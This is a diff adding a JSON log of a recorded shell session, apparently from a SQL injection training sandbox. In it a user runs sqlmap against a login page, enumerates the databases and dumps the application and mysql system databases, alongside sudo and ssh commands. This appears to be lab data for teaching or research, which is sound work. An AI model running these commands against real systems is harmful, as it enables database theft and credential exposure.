@@ -1,0 +1,74 @@
+{
+ "session_id": "svabensky-SQL_injection_sandbox-117-1",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1610621014.153,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "sqlmap -u \"server/login.php\"",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "sudo -s",
+   "t_start": 519.6659998893738,
+   "t_enter": 519.6659998893738,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "ssh harden@server",
+   "t_start": 562.8599998950958,
+   "t_enter": 562.8599998950958,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "sqlmap -u \"server/login.php\" --forms",
+   "t_start": 1970.6209998130798,
+   "t_enter": 1970.6209998130798,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "sqlmap -u \"server/login.php\" --forms --dbs",
+   "t_start": 1999.6539998054504,
+   "t_enter": 1999.6539998054504,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "sqlmap -u \"server/login.php\" --forms -D app --dump-all",
+   "t_start": 2029.651999950409,
+   "t_enter": 2029.651999950409,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "sqlmap -u \"server/login.php\" --forms -D mysql --dump-all",
+   "t_start": 2210.7619998455048,
+   "t_enter": 2210.7619998455048,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
